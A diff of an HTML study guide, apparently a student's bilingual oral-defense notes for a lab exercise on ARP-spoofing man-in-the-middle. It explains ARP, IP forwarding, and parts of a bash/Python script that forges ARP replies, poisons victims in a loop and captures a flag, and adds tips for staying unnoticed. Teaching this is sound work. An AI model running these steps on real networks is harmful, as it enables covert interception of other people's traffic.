@@ -13,40 +13,39 @@
 *{box-sizing:border-box}
 body{margin:0;background:var(--bg);color:var(--txt);
   font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,"PingFang SC","Microsoft YaHei",sans-serif;
-  line-height:1.65;font-size:16px}
+  line-height:1.7;font-size:16px}
 header{padding:28px 20px;border-bottom:1px solid var(--line);background:linear-gradient(180deg,#141b24,#0f1419)}
-.wrap{max-width:980px;margin:0 auto;padding:0 20px}
+.wrap{max-width:1000px;margin:0 auto;padding:0 20px}
 h1{margin:0 0 6px;font-size:26px}
-h2{font-size:21px;margin:38px 0 12px;padding-bottom:6px;border-bottom:1px solid var(--line)}
-h3{font-size:17px;margin:22px 0 8px;color:var(--accent)}
+h2{font-size:22px;margin:46px 0 14px;padding-bottom:8px;border-bottom:2px solid var(--line)}
+h3{font-size:17px;margin:26px 0 8px;color:var(--accent)}
+h4{font-size:15px;margin:18px 0 6px;color:var(--warn)}
 .sub{color:var(--mut);margin:0}
 .toc{display:flex;flex-wrap:wrap;gap:8px;margin:18px 0 0}
 .toc a{background:var(--pill);color:var(--txt);text-decoration:none;padding:6px 11px;border-radius:999px;font-size:13px;border:1px solid var(--line)}
 .toc a:hover{border-color:var(--accent)}
 p{margin:10px 0}
 .zh{color:var(--mut);font-size:14.5px;border-left:3px solid var(--line);padding-left:12px;margin:8px 0}
-.bd{font-size:14.5px;margin:8px 0}
-.bd b{color:var(--warn);font-weight:600}
+.key{background:rgba(90,169,255,.08);border:1px solid var(--border,#2a3340);border-left:3px solid var(--accent);border-radius:8px;padding:10px 14px;margin:12px 0}
 .card{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px 18px;margin:14px 0}
 details{background:var(--card);border:1px solid var(--line);border-radius:12px;margin:12px 0;overflow:hidden}
 details[open]{border-color:var(--accent)}
 summary{cursor:pointer;padding:12px 16px;font-weight:600;list-style:none;background:var(--card2);font-size:14.5px}
 summary::-webkit-details-marker{display:none}
 summary::before{content:"❓ "}
-.inner{padding:8px 16px 14px}
-.why{margin:10px 0 2px}
-.why summary::before{content:"❓ "}
+.inner{padding:10px 16px 14px}
+.step{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:6px 18px 14px;margin:16px 0}
 code{background:var(--code);padding:2px 6px;border-radius:5px;font-family:"SF Mono",Consolas,Menlo,monospace;font-size:13.5px;color:#cfe3ff}
-pre{background:var(--code);border:1px solid var(--line);border-radius:10px;padding:14px;overflow:auto;font-size:13px;line-height:1.55}
+pre{background:var(--code);border:1px solid var(--line);border-radius:10px;padding:14px;overflow:auto;font-size:13px;line-height:1.55;margin:10px 0}
 pre code{background:none;padding:0;color:#d7e2ee}
 table{width:100%;border-collapse:collapse;margin:12px 0;font-size:14px}
 th,td{border:1px solid var(--line);padding:8px 10px;text-align:left;vertical-align:top}
 th{background:var(--card2);color:var(--accent)}
-td.k{color:var(--warn);white-space:nowrap}
+td.k{color:var(--warn);white-space:nowrap;font-family:"SF Mono",Consolas,Menlo,monospace;font-size:13px}
 .q{color:var(--good);font-weight:600}
 .cmp{display:grid;grid-template-columns:1fr 1fr;gap:12px}
 .cmp>div{background:var(--card2);border:1px solid var(--line);border-radius:10px;padding:12px}
-.cmp h4{margin:0 0 6px;font-size:14px}
+.cmp h4{margin:0 0 6px;font-size:14px;color:inherit}
 .links a{color:var(--accent)}
 .foot{color:var(--mut);font-size:13px;text-align:center;padding:30px 0}
 @media(max-width:640px){.cmp{grid-template-columns:1fr}}
@@ -73,55 +72,94 @@ td.k{color:var(--warn);white-space:nowrap}
 
 <!-- ============ 1 CORE Q&A ============ -->
 <h2 id="qa">1 · Core defense questions</h2>
-<p class="sub">The questions the examiners flagged. English answer first, Chinese note below.</p>
+<p class="sub">Every question the examiners flagged, plus likely follow-ups. English answer, Chinese note below.</p>
 
 <details open>
-  <summary><span class="q">Q1.</span> How does Mallory know whom to forward to? Is forwarding automatic? Why?</summary>
+  <summary><span class="q">Q1.</span> How does Mallory know whom to forward to?</summary>
   <div class="inner">
-    <p>Mallory does <strong>not</strong> use ARP to decide the destination. Every redirected frame still carries the <strong>real destination IP</strong> in its IP header. The kernel, acting as a router, reads that IP, sees it is on <code>eth1</code>, and resolves the <strong>real MAC</strong> from Mallory's own ARP cache — which is correct because I pinned static entries (<code>arp -s</code>).</p>
-    <p><strong>Automatic?</strong> On this instance yes, because <code>/proc/sys/net/ipv4/ip_forward = 1</code>. With forwarding on, the kernel routes IP packets not addressed to it (decrementing TTL and updating the checksum). If it were <code>0</code> the host would drop them and I'd relay manually.</p>
-    <p class="zh">中文:转发目的来自封包的 IP 头(真实目的 IP),不是 ARP。内核当路由器,用真实目的 IP 查到在 eth1、再从我自己的 ARP 缓存(静态项,真 MAC)解析后发出。本实例 <code>ip_forward=1</code> 所以自动(并减 TTL、更新校验和);为 0 则丢弃,需手动转。</p>
+    <p>From the <strong>real destination IP in the IP header</strong> — not from ARP. ARP poisoning only changed the Ethernet MAC; the inner IP packet still says "to Bob (10.10.27.3)". My kernel reads that IP and resolves the <strong>real MAC</strong> from my <em>own</em> ARP cache, which is still correct because I pinned Alice's and Bob's real MACs as static entries (<code>arp -s</code>). The victims' caches hold lies; mine holds the truth.</p>
+    <p class="zh">中文:靠封包 IP 头里的真实目的 IP(不是 ARP)。投毒只改了以太 MAC,内层 IP 仍写着「发给 Bob」。内核读这个 IP,再从我自己的 ARP 缓存(静态项,真 MAC)解析——他们的缓存是谎言,我的是真相。</p>
+  </div>
+</details>
+
+<details open>
+  <summary><span class="q">Q2.</span> Does the forwarding happen automatically? Why? <span style="color:var(--warn)">(their favourite)</span></summary>
+  <div class="inner">
+    <div class="key"><strong>Be crisp:</strong> ARP poisoning ≠ forwarding. Poisoning only <em>redirects</em> frames to me. Relaying them on to the real recipient is a <em>separate</em> step, and whether it is automatic depends on <strong>IP forwarding</strong>.</div>
+    <ul>
+      <li>If <code>/proc/sys/net/ipv4/ip_forward = 1</code>: the kernel acts as a <strong>router</strong> and relays automatically — it reads the real destination IP, looks it up, uses the real MAC from my static cache, decrements TTL, updates the checksum, and sends.</li>
+      <li>If it is <code>0</code>: the host <strong>drops</strong> packets not addressed to its own IP, so I'd have to forward manually (a forwarder that re-injects each frame with <code>raw_packet</code>).</li>
+    </ul>
+    <p><strong>On my instance <code>ip_forward</code> was 1</strong>, so forwarding was automatic — I confirmed it in <code>tcpdump -e</code>: my MAC relaying Alice→Bob frames on to Bob's real MAC. (The lab's generic prep note assumes the <code>ip_forward=0</code> case, where you'd arrange it yourself; I state what I actually observed.)</p>
+    <p class="zh">中文:关键一句——投毒 ≠ 转发;投毒只「改道」到我,转发是另一步,是否自动取决于 ip_forward。本实例为 1,内核当路由器自动转发(读真实目的 IP、用静态缓存的真 MAC、减 TTL、更新校验和);若为 0 则主机丢弃、需手动转发。我这台是自动的,并在 tcpdump 里看到「我→Bob 真 MAC」证实。</p>
   </div>
 </details>
 
 <details>
-  <summary><span class="q">Q2.</span> Walk through each step to get the secret, and why.</summary>
+  <summary><span class="q">Q3.</span> Describe each step you took to get the secret, and why.</summary>
   <div class="inner">
     <ol>
-      <li><strong>Recon</strong> — a broadcast ARP request every ~10s gives both IPs; I never see Bob's unicast reply → the switch blocks passive sniffing.</li>
+      <li><strong>Recon</strong> — a broadcast ARP request every ~10s reveals both IPs; I never see Bob's unicast reply → the switch blocks passive sniffing.</li>
       <li><strong>Discover</strong> — my IP/MAC from the interface; Alice/Bob IPs from the subnet prefix (.2/.3); their MACs via one <code>ping</code> + ARP cache.</li>
       <li><strong>Forge</strong> two ARP replies: "Bob is at my MAC" (to Alice), "Alice is at my MAC" (to Bob).</li>
       <li><strong>Pin</strong> the real MACs with <code>arp -s</code> so forwarding stays correct.</li>
       <li><strong>Poison</strong> in a loop every 2s (caches expire, real ARP corrects).</li>
-      <li><strong>Forward + capture</strong>: kernel relays (ip_forward=1); extract <code>CTF{…}</code>.</li>
+      <li><strong>Forward + capture</strong>: kernel relays; extract <code>CTF{…}</code> from the pcap.</li>
       <li><strong>Clean up</strong>: stop, delete static entries; victims self-heal.</li>
     </ol>
-    <p class="zh">中文:侦察→推导地址→伪造两谎→钉静态项→循环投毒→转发+抓包取旗标→收尾还原。</p>
+    <p class="zh">中文:侦察→推导地址→伪造两谎→钉静态项→循环投毒→转发+抓包取旗标→收尾还原。每步「为什么」见第 4 节。</p>
   </div>
 </details>
 
 <details>
-  <summary><span class="q">Q3.</span> Why does the attack work at all?</summary>
+  <summary><span class="q">Q4.</span> Why is ARP vulnerable?</summary>
   <div class="inner">
-    <p>ARP is <strong>stateless and unauthenticated</strong>. A host caches any IP→MAC it's told and can't verify the sender — it accepts unsolicited replies, and most stacks also update from the <em>sender fields</em> of a request. So a forged mapping is simply believed.</p>
-    <p class="zh">中文:ARP 无状态、无认证,照单全收、无法核实来源;连没问就来的 reply、甚至 request 的 sender 字段都会用来更新缓存。</p>
+    <p>ARP is <strong>stateless and unauthenticated</strong>. A host caches any IP→MAC it's told and cannot verify the sender — it accepts unsolicited replies, and most stacks also update from the <em>sender fields</em> of a request. There is no signature, no challenge, nothing proving who sent the mapping.</p>
+    <p class="zh">中文:ARP 无状态、无认证,照单全收、无法核实来源;没问就来的 reply、甚至 request 的 sender 字段都会被用来更新缓存——没有签名、没有质询,无法证明是谁发的。</p>
   </div>
 </details>
 
 <details>
-  <summary><span class="q">Q4.</span> Explain <code>raw_packet.c</code>.</summary>
+  <summary><span class="q">Q5.</span> How a raw ARP frame is laid out (dest/src MAC, opcode, sender/target).</summary>
   <div class="inner">
-    <p>It builds one Ethernet frame and sends one packet. With a <code>PF_PACKET</code>/<code>SOCK_DGRAM</code> socket the kernel writes the Ethernet header (src = eth1's MAC, dst + EtherType from my args). It parses the MAC, reads the payload file, gets the interface index with <code>ioctl</code>, and sends with <code>sendto</code>. The payload file is only the 28-byte ARP message. Full detail in <a href="#rawpkt" style="color:var(--accent)">section 5</a>.</p>
-    <p class="zh">中文:组一帧、发一包;SOCK_DGRAM 让内核补乙太头;payload 只放 28 字节 ARP。详见第 5 节。</p>
+    <p>A full frame = <strong>Ethernet header</strong> (dst MAC, src MAC, EtherType <code>0x0806</code>) + <strong>ARP message</strong> (28 bytes). In my attack the kernel writes the Ethernet header (via <code>raw_packet</code>), and my payload file is the 28-byte ARP message.</p>
+    <table>
+      <tr><th>Ethernet header</th><th>ARP message (payload, 28 B)</th></tr>
+      <tr><td>dst MAC (6) · src MAC (6) · EtherType 0x0806 (2)</td><td>htype(2) ptype(2) hlen(1) plen(1) opcode(2) · <strong>SHA</strong>(6) <strong>SPA</strong>(4) <strong>THA</strong>(6) <strong>TPA</strong>(4)</td></tr>
+    </table>
+    <p>Opcode: 1 = request, 2 = reply. The lie is in <strong>SHA + SPA</strong> (sender MAC = me, sender IP = the peer). Full table in <a href="#basics" style="color:var(--accent)">section 2.3</a>.</p>
+    <p class="zh">中文:整帧 = 以太头(目的MAC/源MAC/EtherType 0x0806)+ 28 字节 ARP。谎言在 SHA+SPA。注意以太头的「目的 MAC」≠ ARP 里的「Target MAC(THA)」。</p>
   </div>
 </details>
 
 <details>
-  <summary><span class="q">Q5.</span> Authenticity &amp; MITM (e.g. hijacking Diffie–Hellman).</summary>
+  <summary><span class="q">Q6.</span> Conceptual: authenticity &amp; MITM (hijacking Diffie–Hellman).</summary>
   <div class="inner">
-    <p>MITM breaks confidentiality/integrity whenever endpoints don't <strong>authenticate</strong> each other. Plain Diffie–Hellman agrees a key but proves nothing about <em>who</em> with — a man in the middle runs a separate DH with each side and relays, decrypting/re-encrypting. The fix is authenticity: bind the exchange to an identity with signatures/certificates (PKI), pre-shared or known host keys (authenticated DH, as in TLS/SSH). Same idea one layer down: ARP has no authenticity, so the switch must enforce bindings (DAI) or secrecy must come from an authenticated layer above.</p>
+    <p>MITM breaks confidentiality/integrity whenever endpoints don't <strong>authenticate</strong> each other. Plain Diffie–Hellman agrees a key but proves nothing about <em>who</em> with — a man in the middle runs a separate DH with each side and relays, decrypting/re-encrypting. The fix is authenticity: bind the exchange to an identity with signatures/certificates (PKI), pre-shared or known host keys — authenticated DH, as in TLS/SSH. Same idea one layer down: ARP has no authenticity, so the switch must enforce bindings (DAI) or secrecy must come from an authenticated layer above.</p>
     <p class="zh">中文:端点不互认时 MITM 可行。裸 DH 只协商密钥、不证身份,中间人与双方各做一次 DH、握两把密钥、透明转译。解法=认证(签名/证书/预共享/主机密钥),如 TLS、SSH。ARP 同理无认证,靠交换机绑定或上层加密兜底。</p>
   </div>
+</details>
+
+<h3>Likely follow-ups</h3>
+<details>
+  <summary><span class="q">Q7.</span> Why can't you just sniff on a switched LAN?</summary>
+  <div class="inner"><p>A switch learns which MAC is on which port and forwards each <strong>unicast</strong> frame only to that port, so Alice↔Bob traffic never reaches my port. (A hub would broadcast to all.) ARP poisoning redirects the frames at layer 2 so they physically arrive at me.</p>
+  <p class="zh">中文:交换机按 MAC 表只把单播帧送到对应端口,别人之间的流量到不了我;投毒在二层把帧「改道」到我这。</p></div>
+</details>
+<details>
+  <summary><span class="q">Q8.</span> Request vs reply — broadcast or unicast?</summary>
+  <div class="inner"><p>A request is <strong>broadcast</strong> (<code>ff:ff:ff:ff:ff:ff</code>), so everyone including me sees it. A reply is <strong>unicast</strong> back to the asker, so the switch delivers it only to that port. That's why I see the requests but not Bob's reply.</p>
+  <p class="zh">中文:request 广播(人人收得到),reply 单播(只给发问者)。所以我看得到 request、看不到 Bob 的 reply。</p></div>
+</details>
+<details>
+  <summary><span class="q">Q9.</span> How do you confirm the MITM is actually working?</summary>
+  <div class="inner"><p>In <code>tcpdump -e</code>: (a) my forged packets leaving every 2s; (b) Alice's/Bob's data frames arriving at <em>my</em> MAC but destined for the other's IP; (c) my MAC forwarding them to the real MACs. Capturing both directions of the chat (including Bob's reply) proves I'm in the middle of both directions.</p>
+  <p class="zh">中文:tcpdump -e 里看到:我每 2 秒发的假包、受害者数据帧目的 MAC 变成我、我再转发给真 MAC;抓到双向对话(含 Bob 回复)=确实在中间。</p></div>
+</details>
+<details>
+  <summary><span class="q">Q10.</span> How do you avoid Alice and Bob noticing?</summary>
+  <div class="inner"><p>Keep forwarding so their connection never drops; keep the poison loop running so the mapping doesn't lapse (which would cause retransmits); and on exit, delete my static entries and let their caches heal from normal ARP. The secret is read passively in transit — I don't modify it.</p>
+  <p class="zh">中文:持续转发让连线不断;持续投毒别让映射失效(否则重传可疑);退出时删静态项、让缓存自愈。秘密是过路时被动读取,不改动。</p></div>
 </details>
 
 <!-- ============ 2 FOUNDATIONS ============ -->
@@ -136,7 +174,7 @@ td.k{color:var(--warn);white-space:nowrap}
   <tr><td class="k">Link</td><td>Local delivery, MAC addressing (Ethernet)</td><td>Frame</td></tr>
 </table>
 <p>Sending encapsulates downward: Data → TCP Segment → IP Packet → Ethernet Frame → wire; receiving decapsulates back up.</p>
-<p class="zh">中文:发送逐层封装,接收逐层解封装。注意:<strong>ARP 不在 IP Packet 里</strong>,它直接封装在 Ethernet Frame 中(EtherType 0x0806)。</p>
+<p class="zh">中文:发送逐层封装,接收逐层解封装。<strong>ARP 不在 IP Packet 里</strong>,它直接封装在 Ethernet Frame 中(EtherType 0x0806)。</p>
 
 <h3>2.2 Ethernet frame &amp; MAC vs IP</h3>
 <table>
@@ -144,13 +182,13 @@ td.k{color:var(--warn);white-space:nowrap}
   <tr><td class="k">Destination MAC</td><td>who the frame goes to on this link</td></tr>
   <tr><td class="k">Source MAC</td><td>who sent it</td></tr>
   <tr><td class="k">EtherType</td><td>upper-layer protocol (0x0800 IPv4, 0x0806 ARP)</td></tr>
-  <tr><td class="k">Payload</td><td>the carried data (e.g. an IP packet, or an ARP message)</td></tr>
+  <tr><td class="k">Payload</td><td>the carried data (IP packet, or ARP message)</td></tr>
   <tr><td class="k">FCS</td><td>frame check sequence</td></tr>
 </table>
-<p class="zh">中文:<strong>MAC</strong>=链路层地址,决定「这一跳帧交给谁」;<strong>IP</strong>=网络层地址,决定「最终去哪」。<strong>eth1</strong> 是网络接口,MAC 是它的链路层地址。</p>
+<p class="zh">中文:<strong>MAC</strong>=链路层地址,决定「这一跳帧交给谁」;<strong>IP</strong>=网络层地址,决定「最终去哪」。eth1 是接口,MAC 是它的地址。</p>
 
-<h3>2.3 ARP (Address Resolution Protocol)</h3>
-<p>ARP maps an IPv4 address to a MAC on the local link. Alice wanting Bob's MAC broadcasts a request <code>who-has 10.10.27.3 tell 10.10.27.2</code>; Bob replies <code>10.10.27.3 is-at BB:BB:…</code>; Alice caches <code>10.10.27.3 → BB:BB:…</code>.</p>
+<h3>2.3 ARP (Address Resolution Protocol) — 28-byte message</h3>
+<p>Maps an IPv4 address to a MAC on the local link. Request <code>who-has 10.10.27.3 tell 10.10.27.2</code> → reply <code>10.10.27.3 is-at BB:BB:…</code> → cached.</p>
 <table>
   <tr><th>ARP field</th><th>Size</th><th>Note</th></tr>
   <tr><td class="k">Hardware type</td><td>2</td><td>1 = Ethernet</td></tr>
@@ -158,31 +196,30 @@ td.k{color:var(--warn);white-space:nowrap}
   <tr><td class="k">Hardware size</td><td>1</td><td>6</td></tr>
   <tr><td class="k">Protocol size</td><td>1</td><td>4</td></tr>
   <tr><td class="k">Opcode</td><td>2</td><td>1 = request, 2 = reply</td></tr>
-  <tr><td class="k">Sender MAC</td><td>6</td><td>SHA</td></tr>
-  <tr><td class="k">Sender IP</td><td>4</td><td>SPA</td></tr>
-  <tr><td class="k">Target MAC</td><td>6</td><td>THA</td></tr>
-  <tr><td class="k">Target IP</td><td>4</td><td>TPA — total = <strong>28 bytes</strong></td></tr>
+  <tr><td class="k">Sender MAC (SHA)</td><td>6</td><td>the lie: <strong>my MAC</strong></td></tr>
+  <tr><td class="k">Sender IP (SPA)</td><td>4</td><td>the lie: <strong>the peer's IP</strong></td></tr>
+  <tr><td class="k">Target MAC (THA)</td><td>6</td><td>victim's MAC (0 for a request)</td></tr>
+  <tr><td class="k">Target IP (TPA)</td><td>4</td><td>victim's IP — total = <strong>28 bytes</strong></td></tr>
 </table>
-<p class="zh">中文:注意两个 0x08xx 别混:<strong>Ethernet EtherType 0x0806</strong> = 这帧装的是 ARP;<strong>ARP Protocol Type 0x0800</strong> = ARP 要解析的协议地址是 IPv4。<code>struct.pack('!HHBBH6s4s6s4s')</code> 正好对应这 9 个字段。</p>
+<p class="zh">中文:两个 0x08xx 别混:<strong>EtherType 0x0806</strong>=这帧装 ARP;<strong>ARP Protocol Type 0x0800</strong>=ARP 解析的是 IPv4。<code>struct.pack('!HHBBH6s4s6s4s')</code> 正好 9 字段。</p>
 
 <h3>2.4 Socket, Kernel, Network Interface</h3>
 <table>
   <tr><th>Term</th><th>What it is</th></tr>
-  <tr><td class="k">Socket</td><td>the API between a program and the kernel's networking. <code>socket(PF_PACKET, SOCK_DGRAM, …)</code> returns a file descriptor; the program then asks the kernel to act through it. Not a network layer, not a NIC.</td></tr>
-  <tr><td class="k">Kernel</td><td>runs the protocol stack: socket management, Ethernet/IP processing, routing, ARP management, IP forwarding, NIC driver. It <em>can</em> forward, but only if configured (ip_forward=1) and permitted.</td></tr>
-  <tr><td class="k">Interface (eth1)</td><td>a network interface; the MAC is its link-layer address, the IP is the network-layer address assigned to it. In raw_packet, eth1 decides which interface sends.</td></tr>
+  <tr><td class="k">Socket</td><td>the API between a program and the kernel's networking; <code>socket(…)</code> returns a file descriptor. Not a layer, not a NIC.</td></tr>
+  <tr><td class="k">Kernel</td><td>runs the stack: sockets, Ethernet/IP processing, routing, ARP, IP forwarding, NIC driver. It <em>can</em> forward, only if configured (ip_forward=1).</td></tr>
+  <tr><td class="k">Interface (eth1)</td><td>a network interface; the MAC is its link-layer address, the IP its network-layer address.</td></tr>
 </table>
-<p class="zh">中文:Socket=程序↔内核的网络接口(API),返回文件描述符;Kernel=执行协议栈、路由、ARP、转发的操作系统核心;eth1=网卡接口,MAC 是它的链路层地址。</p>
 
 <!-- ============ 3 MITM PRINCIPLE ============ -->
 <h2 id="mitm">3 · ARP spoofing &amp; MITM principle</h2>
-<p>Normally Alice's cache has <code>Bob IP → Bob MAC</code>. I forge ARP so she learns <code>Bob IP → Mallory MAC</code>. The key point: <strong>the IP destination is unchanged</strong> — only the Ethernet destination MAC changes.</p>
+<p>Normally Alice's cache has <code>Bob IP → Bob MAC</code>. I forge ARP so she learns <code>Bob IP → Mallory MAC</code>. Key point: <strong>the IP destination is unchanged — only the Ethernet destination MAC changes.</strong></p>
 <table>
   <tr><th></th><th>Normal</th><th>After spoofing</th></tr>
   <tr><td class="k">Ethernet dst MAC</td><td>Bob MAC</td><td><strong>Mallory MAC</strong></td></tr>
   <tr><td class="k">IP destination</td><td>Bob IP</td><td>Bob IP (unchanged)</td></tr>
 </table>
-<p>Because the frame now arrives at Mallory's MAC, Mallory's NIC accepts it and the kernel can read the inner IP packet. <strong>Receiving</strong> and <strong>forwarding</strong> are separate: receiving = the frame is handed to Mallory; forwarding = the kernel decides (per routing + ip_forward) whether to send it on to Bob.</p>
+<div class="key"><strong>Redirect vs forward:</strong> poisoning only makes the frame <em>arrive</em> at me (redirect). Reading it and sending it on to Bob (forward) is a separate concern decided by IP forwarding — see Q2.</div>
 <h3>Forwarding, before and after</h3>
 <table>
   <tr><th>Field</th><th>Alice → Mallory</th><th>Mallory → Bob</th></tr>
@@ -191,41 +228,73 @@ td.k{color:var(--warn);white-space:nowrap}
   <tr><td class="k">IP source</td><td>Alice IP</td><td>Alice IP</td></tr>
   <tr><td class="k">IP destination</td><td>Bob IP</td><td>Bob IP</td></tr>
 </table>
-<p class="zh">中文:ARP 投毒不改 IP 包,而是让 Alice 之后「构造以太帧时用了错的 MAC」。帧到 Mallory→内核读出 IP 包→按路由和 ip_forward 决定是否转发给 Bob(转发会减 TTL、更新校验和)。双向 MITM 需让 Bob→Alice 也经过 Mallory。</p>
+<p class="zh">中文:投毒不改 IP 包,只让 Alice 构造以太帧时用错 MAC。帧「到我」=改道;「再发给 Bob」=转发,由 ip_forward 决定(见 Q2)。双向 MITM 需让 Bob→Alice 也经过我。</p>
 
 <!-- ============ 4 SCRIPT (DETAILED) ============ -->
 <h2 id="script">4 · <code>mitm_script.sh</code> — detailed walkthrough</h2>
-<p class="sub">Each part: the code, a per-command breakdown (EN + 中文), and a "why we do it this way" Q&amp;A.</p>
+<p class="sub">Each part is separated: code, a token-by-token breakdown (EN + 中文), and a "why" Q&amp;A.</p>
 
-<h3>Part 1 — Discover my own IP/MAC and derive the victims' IPs</h3>
+<h3>Bash symbols used throughout</h3>
+<table>
+  <tr><th>Symbol</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">name(){ … }</td><td>define a function</td><td>定义函数</td></tr>
+  <tr><td class="k">$( … )</td><td>command substitution — run it, use its output</td><td>命令替换,取其输出</td></tr>
+  <tr><td class="k">"$VAR" "$1"</td><td>a variable / the function's 1st argument, quoted so spaces are safe</td><td>变量 / 函数第 1 个参数,加引号防空格</td></tr>
+  <tr><td class="k">|</td><td>pipe — left output feeds right command</td><td>管线,左输出喂右</td></tr>
+  <tr><td class="k">&gt;/dev/null 2&gt;&amp;1</td><td>discard stdout and stderr</td><td>丢弃标准输出和错误</td></tr>
+  <tr><td class="k">&amp;&amp;</td><td>run the right side only if the left succeeded</td><td>左边成功才执行右边</td></tr>
+  <tr><td class="k">[ -z "$X" ]</td><td>true if string X is empty</td><td>X 为空则为真</td></tr>
+  <tr><td class="k">while … ; do … ; done</td><td>loop; <code>sleep N</code> pauses N seconds</td><td>循环;sleep N 暂停 N 秒</td></tr>
+</table>
+
+<div class="step">
+<h4>Part 1 — Discover my own IP/MAC and derive the victims' IPs</h4>
 <pre><code>MY_IP=$(ifconfig "$IFACE" | awk '/inet /{print $2}')
 MY_MAC=$(cat /sys/class/net/"$IFACE"/address)
 PREFIX=$(echo "$MY_IP" | cut -d. -f1-3)
 ALICE_IP="$PREFIX.2" ; BOB_IP="$PREFIX.3"</code></pre>
-<p class="bd"><b>ifconfig "$IFACE"</b> prints the interface config · <b>| awk '/inet /{print $2}'</b> keeps the line with <code>inet</code> and prints its 2nd field = the IPv4. <br><b>cat /sys/class/net/eth1/address</b> reads the NIC's MAC from a kernel file. <br><b>cut -d. -f1-3</b> splits on "." (<code>-d.</code>) and keeps fields 1–3 (<code>-f1-3</code>) → the <code>10.10.27</code> prefix.</p>
-<p class="zh">中文:awk 取 inet 行第 2 列 = IP;/sys 文件直接给 MAC;cut 以「.」分隔取前 3 段得 /24 前缀;再按拓扑拼出 Alice=.2、Bob=.3。</p>
-<details class="why"><summary>Why derive the addresses instead of hard-coding them?</summary><div class="inner">
-<p><b>A:</b> MAC and IP values can change when the instance restarts. Deriving them at runtime means the script just works on any instance with no editing, and it's one less thing to get wrong in a live demo.</p>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">ifconfig "$IFACE"</td><td>print eth1's config</td><td>打印 eth1 配置</td></tr>
+  <tr><td class="k">awk '/inet /{print $2}'</td><td>on the line matching <code>inet</code>, print field 2 = the IPv4</td><td>在含 inet 的行打印第 2 列 = IP</td></tr>
+  <tr><td class="k">cat /sys/class/net/eth1/address</td><td>read the NIC's MAC from a kernel file</td><td>从内核文件读网卡 MAC</td></tr>
+  <tr><td class="k">cut -d. -f1-3</td><td>split on "." , keep parts 1–3 → the /24 prefix</td><td>以「.」分隔取前 3 段 = /24 前缀</td></tr>
+</table>
+<details><summary>Why derive the addresses instead of hard-coding them?</summary><div class="inner">
+<p><b>A:</b> MAC/IP values can change when the instance restarts. Deriving them at runtime means the script just works on any instance — nothing to edit, one less thing to get wrong in a live demo.</p>
 <p class="zh">中文:实例重启后 MAC/IP 可能变;运行时自动推导就不用改脚本、现场演示也不易出错。</p>
 </div></details>
+</div>
 
-<h3>Part 2 — Resolve the victims' MACs</h3>
+<div class="step">
+<h4>Part 2 — Resolve the victims' MACs</h4>
 <pre><code>resolve_mac() {
   ping -c1 -W1 "$1" &gt;/dev/null 2&gt;&amp;1
   sudo arp -i "$IFACE" -n "$1" | awk '/:/{print $3; exit}'
-}</code></pre>
-<p class="bd"><b>ping -c1 -W1</b> sends 1 packet (<code>-c1</code>), waits at most 1s (<code>-W1</code>) · <b>&gt;/dev/null 2&gt;&amp;1</b> throws away its output. <br><b>arp -i eth1 -n "$1"</b> shows that one cache entry numerically · <b>awk '/:/{print $3; exit}'</b> prints field 3 of the line containing a colon (the MAC) and stops.</p>
-<p class="zh">中文:ping 一次触发解析;<code>&gt;/dev/null 2&gt;&amp;1</code> 把输出丢掉;arp -n 读该项;awk <code>/:/</code> 只匹配带冒号的行(只有 MAC 带冒号),打印第 3 列。</p>
-<details class="why"><summary>Why ping first, instead of just reading the cache?</summary><div class="inner">
-<p><b>A:</b> On a switch I can't sniff Bob's unicast reply, so his MAC isn't in my cache yet. A single ping makes <em>my own</em> kernel send an ARP request and cache the answer — then I read it back. It's a tiny, one-time active step.</p>
-<p class="zh">中文:交换网络里我看不到 Bob 的单播回复,缓存里本来没有他的 MAC;ping 一次让自己内核去解析并缓存,再读出来——只是一次性的小动作。</p>
+}
+ALICE_MAC=$(resolve_mac "$ALICE_IP")
+BOB_MAC=$(resolve_mac "$BOB_IP")
+[ -z "$ALICE_MAC" ] &amp;&amp; { echo "cannot resolve Alice MAC"; exit 1; }
+[ -z "$BOB_MAC" ]   &amp;&amp; { echo "cannot resolve Bob MAC";   exit 1; }</code></pre>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">ping -c1 -W1</td><td>send 1 packet (-c1), wait ≤1s (-W1)</td><td>发 1 个包,最多等 1 秒</td></tr>
+  <tr><td class="k">arp -i eth1 -n "$1"</td><td>show that one cache entry, numeric</td><td>数字显示该缓存项</td></tr>
+  <tr><td class="k">awk '/:/{print $3; exit}'</td><td>print field 3 of the line with a colon (the MAC), then stop</td><td>打印带冒号的行第 3 列(MAC)后停止</td></tr>
+  <tr><td class="k">[ -z … ] &amp;&amp; { …; exit 1; }</td><td>if empty (resolution failed), print error and quit</td><td>若为空(解析失败)报错退出</td></tr>
+</table>
+<details><summary>Why ping first, instead of just reading the cache?</summary><div class="inner">
+<p><b>A:</b> On a switch I can't sniff Bob's unicast reply, so his MAC isn't in my cache yet. A single ping makes <em>my own</em> kernel send an ARP request and cache the answer — then I read it back. Tiny, one-time active step.</p>
+<p class="zh">中文:交换网络里看不到 Bob 的单播回复,缓存里本没有他的 MAC;ping 一次让自己内核解析并缓存,再读出来。</p>
 </div></details>
-<details class="why"><summary>Why match <code>/:/</code> for the MAC?</summary><div class="inner">
-<p><b>A:</b> In the arp output the MAC is the only field that contains colons; the header row and the IP don't. So <code>/:/</code> cleanly selects the data line and skips the header, and if the entry is incomplete (no MAC) it prints nothing.</p>
-<p class="zh">中文:arp 输出里只有 MAC 带冒号,表头和 IP 都没有;<code>/:/</code> 刚好只选中数据行、跳过表头;若是 incomplete 就什么都不输出。</p>
+<details><summary>Why match <code>/:/</code> for the MAC?</summary><div class="inner">
+<p><b>A:</b> In the arp output only the MAC contains colons; the header row and the IP don't. So <code>/:/</code> selects the data line and skips the header, and prints nothing if the entry is incomplete.</p>
+<p class="zh">中文:arp 输出里只有 MAC 带冒号,表头和 IP 都没有;<code>/:/</code> 刚好选中数据行、跳过表头;incomplete 则不输出。</p>
 </div></details>
+</div>
 
-<h3>Part 3 — Build the forged ARP replies</h3>
+<div class="step">
+<h4>Part 3 — Build the forged ARP replies</h4>
 <pre><code>build_arp() {
   python3 -c "
 import struct,sys
@@ -238,57 +307,82 @@ open(out,'wb').write(struct.pack('!HHBBH6s4s6s4s',
 }
